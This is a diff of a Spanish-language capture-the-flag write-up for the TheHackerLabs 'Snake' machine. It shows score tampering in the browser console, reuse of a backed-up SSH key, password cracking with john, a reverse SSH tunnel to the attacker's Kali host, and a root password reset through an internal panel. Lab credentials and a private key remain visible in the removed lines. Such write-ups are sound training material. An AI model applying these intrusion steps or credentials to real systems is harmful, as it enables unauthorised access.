@@ -1,12 +1,22 @@
 ---
-title: "Snake - TheHackerLabs - Linux"
+title: "TheHackerLabs: Snake — Writeup de Linux, SUID y escape de Docker"
+description: "Resolución de Snake en TheHackerLabs: premio JavaScript, inyección de comandos en binario SUID, escape de Docker y acceso al panel interno mediante túnel SSH."
 date: 2026-12-11
+last_modified_at: 2026-12-11
+img: /assets/img/snake/banner.svg
 tags:
-  - web
-  - javascript
+  - TheHackerLabs
+  - Linux
+  - JavaScript
+  - Command Injection
   - SUID
-  - docker
+  - Docker
+  - SSH
+  - JohnTheRipper
+  - PrivEsc
 ---
+
+![Portada de Snake: TheHackerLabs, Linux, SUID, Docker y SSH](/secnotes/assets/img/snake/banner.svg)
 
 ## TL;DR
 
@@ -124,7 +134,7 @@ Primero el dominio **snake.thl** que lo agregaremos a nuestro archivo */etc/host
 Segundo, una serie de posibles usuarios
 tercero, una premio que se desbloquea al llegar a los 1000 puntos.
 
-![[Pasted image 20261210205652.png]]
+![Pantalla inicial del juego Snake con el premio bloqueado](/secnotes/assets/img/snake/Pasted%20image%2020261210205652.png)
 
 Al inspeccionar la página, vemos que el script del juego está en la ruta */assets/game.js* y que esta escrito en **javascript**
 
@@ -142,7 +152,7 @@ Al revisar el código nos encontramos con esto:
 
 ``` javascript
  /* premio de temporada (codificado) */
-  var PRIZE_B64 = "AXEHegoIHxcTFXoeH3oOHxcKFQgbHht6Hh8JGBYVCw8fGx4VUHp6enp3d3d3d3d3d3d3d3d3d3d3d3d3d3d3d3d3d3d3d3d3d3d3d1B6enp6LykvOygzNXp6YHo0NTIyamhoUHp6enoqOykpLTUoPnpgejApOWM1bWNiCzULDFBQenp6eikpMno0NTIyamhoGmtqdGp0aHRrbmp6dyp6aGhoaFB6enp6cjV6Ljs3ODM/NGB6KSkyejQ1MjJqaGgaKTQ7MT90LjI2encqemhoaGhzUFB6enp6CT8oLDM+NSh6Pj96Ki80Li87OTM1ND8pej4/Nno7KDk7Pj90ehQ1ejY1ejk1Nyo7KC47KXQ=";
+  var PRIZE_B64 = "[OCULTO]"; // contenido del premio omitido
   var PRIZE_K = 0x5a;
 ```
 
@@ -205,11 +215,11 @@ Por eso `window.SNAKE` y `state` son **el mismo objeto**, no dos copias separada
 
 Entonces si cambiamos manualmente el estado de `score` de 0 a 1000, deberíamos ganar sin jugar..
 
-![[Pasted image 20261210212658.png]]
+![Consola del navegador al modificar el puntaje de Snake](/secnotes/assets/img/snake/Pasted%20image%2020261210212617.png)
 
-y magia.. desde la terminal del navegador, cambiamos el valor de score para dejarlo en 1000 pts y desbloquear el premio.
+Al modificar `score` desde la consola, desbloqueamos el premio. La captura muestra el comando antes de que aparezcan las credenciales.
 
-Tenemos las credenciales de un usuario y el modo de acceso al servidor mediante el puerto 2222.
+El premio revela un usuario y su contraseña para acceder por SSH al puerto 2222. La contraseña se omite en esta publicación.
 
 Ingresamos a él, y al listar archivos nos encontramos con una nota y la flag de usuario 
 
@@ -326,29 +336,27 @@ drwx------ 1 root root 4096 Nov 10 13:32 .ssh_backup
 -rw-r--r-- 1 root root  415 Nov 10 14:19 LEEME.txt
 ls .ssh_backup             
 dherediat_id_rsa.b64
-cat .ssh_backup/*
-LS0tLS1CRUdJTiBPUEVOU1NIIFBSSVZBVEUgS0VZLS0tLS0KYjNCbGJuTnphQzFyWlhrdGRqRUFBQUFBQkc1dmJtVUFBQUFFYm05dVpRQUFBQUFBQUFBQkFBQUFNd0FBQUF0emMyZ3RaVwpReU5UVXhPUUFBQUNDOTFlUlFXVE80cTBWUWh1b2gyQzJoKzAycUNTOUJPSTJrNDliN291d2MxUUFBQUppQkZ5a3BnUmNwCktRQUFBQXR6YzJndFpXUXlOVFV4T1FBQUFDQzkxZVJRV1RPNHEwVlFodW9oMkMyaCswMnFDUzlCT0kyazQ5YjdvdXdjMVEKQUFBRUNqbGQrMXdOd2JNaVRwTk96K2I4QXdvMUZOTVZDbzRZejVRSXVhZFFsRFM3M1Y1RkJaTTdpclJWQ0c2aUhZTGFINwpUYW9KTDBFNGphVGoxdnVpN0J6VkFBQUFFMlJvWlhKbFpHbGhkRUJ6Ym1GclpTNTBhR3dCQWc9PQotLS0tLUVORCBPUEVOU1NIIFBSSVZBVEUgS0VZLS0tLS0K
+# El respaldo contiene una clave SSH codificada en base64.
 ```
 
-dentro del directorio *.ssh_backup*, tenemos una clave rsa de un usuario llamado *dherediat*. 
+La clave corresponde al usuario `dherediat`. Decodificamos el archivo directamente en el entorno del laboratorio, sin copiar el material privado al artículo:
 
 ```bash
-mkdir -p /temp/clave
-echo 'LS0tLS1CRUdJTiBPUEVOU1NIIFBSSVZBVEUgS0VZLS0tLS0KYjNCbGJuTnphQzFyWlhrdGRqRUFBQUFBQkc1dmJtVUFBQUFFYm05dVpRQUFBQUFBQUFBQkFBQUFNd0FBQUF0emMyZ3RaVwpReU5UVXhPUUFBQUNDOTFlUlFXVE80cTBWUWh1b2gyQzJoKzAycUNTOUJPSTJrNDliN291d2MxUUFBQUppQkZ5a3BnUmNwCktRQUFBQXR6YzJndFpXUXlOVFV4T1FBQUFDQzkxZVJRV1RPNHEwVlFodW9oMkMyaCswMnFDUzlCT0kyazQ5YjdvdXdjMVEKQUFBRUNqbGQrMXdOd2JNaVRwTk96K2I4QXdvMUZOTVZDbzRZejVRSXVhZFFsRFM3M1Y1RkJaTTdpclJWQ0c2aUhZTGFINwpUYW9KTDBFNGphVGoxdnVpN0J6VkFBQUFFMlJvWlhKbFpHbGhkRUJ6Ym1GclpTNTBhR3dCQWc9PQotLS0tLUVORCBPUEVOU1NIIFBSSVZBVEUgS0VZLS0tLS0K' | base64 -d > /temp/clave/id_ed25519
-chmod 600 /temp/clave/id_ed25519
-cat /temp/clave/id_ed25519
+mkdir -p /tmp/clave
+base64 -d /root/.ssh_backup/dherediat_id_rsa.b64 > /tmp/clave/id_ed25519
+chmod 600 /tmp/clave/id_ed25519
 ```
 
 procedemos a crear una clave e iniciar sesión con este usuario y su clave rsa
 
 ```bash
-ssh -i /temp/clave/id_ed25519 dherediat@172.17.0.1
+ssh -i /tmp/clave/id_ed25519 dherediat@172.17.0.1
 ```
 
 y obtenemos acceso con este usuario
 
 ```bash
-ssh -i /temp/clave/id_ed25519 dherediat@172.17.0.1
+ssh -i /tmp/clave/id_ed25519 dherediat@172.17.0.1
 Welcome to Ubuntu 26.04.1 LTS (GNU/Linux 7.0.0-38-generic x86_64)
 
  * Documentation:  https://docs.ubuntu.com
@@ -410,21 +418,21 @@ john --show pisha.hash
 ```
 
 ```bash
-pisha1.pdf:snickers
+pisha1.pdf:[OCULTO]
 1 password hash cracked, 0 left
 ```
 
-Con la contraseña `snickers`, abrimos el PDF y extraemos su contenido:
+Con la contraseña hallada (oculta aquí), abrimos el PDF y extraemos su contenido. Sustituimos `[OCULTO]` por el valor obtenido al ejecutar `john` en el laboratorio:
 
 ```bash
-qpdf --password=snickers --decrypt pisha1.pdf pisha_abierto.pdf
-pdftotext -upw snickers -layout pisha1.pdf -
+qpdf --password=[OCULTO] --decrypt pisha1.pdf pisha_abierto.pdf
+pdftotext -upw [OCULTO] -layout pisha1.pdf -
 ```
 
-El PDF revela una credencial:
+El PDF revela una credencial del laboratorio; ocultamos la contraseña:
 
 ```
-dherediat:Sn4ke_Adm1n!fFU1
+dherediat:[OCULTO]
 ```
 
 Luego que no encontráramos información de la manera habitual, procedemos a listar en profundidad el servidor. Para esto listamos los servicios que corren en el servidor que no podemos verificar con nmap
@@ -506,7 +514,7 @@ Content-Length: 2442
 
 ```
 
-Como sabemos que podemos conectarnos a gcc solo dentro del servidor, vamos a crear un túnel ssh hacia nuestra máquina para poder ver de forma visual el gestor de cambios de contraseña. También podría hacerse por medio de `curl` y las cookies, pero esta vez lo haremos de este modo.
+El servicio GCC escucha solo en `127.0.0.1:8080` del host SNAKE. Para abrirlo desde Kali, iniciamos **en la sesión SSH de SNAKE** un túnel inverso hacia Kali (`172.16.136.128`). La conexión SSH debe permanecer abierta mientras usamos el navegador.
 
 ```bash
 ssh -N -o ExitOnForwardFailure=yes \
@@ -514,22 +522,17 @@ ssh -N -o ExitOnForwardFailure=yes \
   yorve@172.16.136.128
 ```
 
-`-N` : no abre una shell interactiva, Solo mantiene el túnel ssh
-`-o ExitOnForwardFailure=yes`: Si el túnel falla al crearse, cierra la conexión de inmediato, así no se queda colgado sin saber si funcionó o no.
-`-R 127.0.0.1:18080:127.0.0.1:8080`: `-R` (remote): nuestra máquina -- abre el puerto --> en el lado REMOTO el trafico viaja hacia nosotros.
-`yorve@172.16.136.128`: es el destino del túnel.
+`-N` mantiene la conexión sin abrir otra shell; `ExitOnForwardFailure=yes` termina si no puede abrir el puerto remoto. Con `-R`, Kali escucha en su propio `127.0.0.1:18080` y SSH lleva las solicitudes hasta `127.0.0.1:8080` visto desde SNAKE. En el navegador **de Kali** abrimos `http://127.0.0.1:18080/login` y accedemos al panel GCC. Si la página no carga, comprobamos desde SNAKE que `curl http://127.0.0.1:8080/` responde y que el túnel sigue conectado.
 
-Solo nos queda entrar a `http://127.0.0.1:18080/panel` desde nuestro navegador y tendremos acceso al panel GCC
-
-![[Pasted image 20261211173238.png]]
+![Formulario de acceso al panel interno GCC](/secnotes/assets/img/snake/Pasted%20image%2020261211173238.png)
 
 ponemos las credenciales del usuario `dherediat` 
 
-![[Pasted image 20261211174225.png]]
+![Panel GCC con la cuenta root seleccionada para cambiar la contraseña](/secnotes/assets/img/snake/Pasted%20image%2020261211174225.png)
 
 y podemos cambiar la contraseña del usuario root
 
-![[Pasted image 20261211174409.png]]
+![Confirmación del cambio de contraseña de root en GCC](/secnotes/assets/img/snake/Pasted%20image%2020261211174409.png)
 
 Ya que tenemos una nueva contraseña para root, cancelamos el tunel ssh, y desde la sesión de `dherediat` usamos `su -` y ponemos la nueva contraseña de root. Con esto ya ganamos el acceso con este usuario.
 
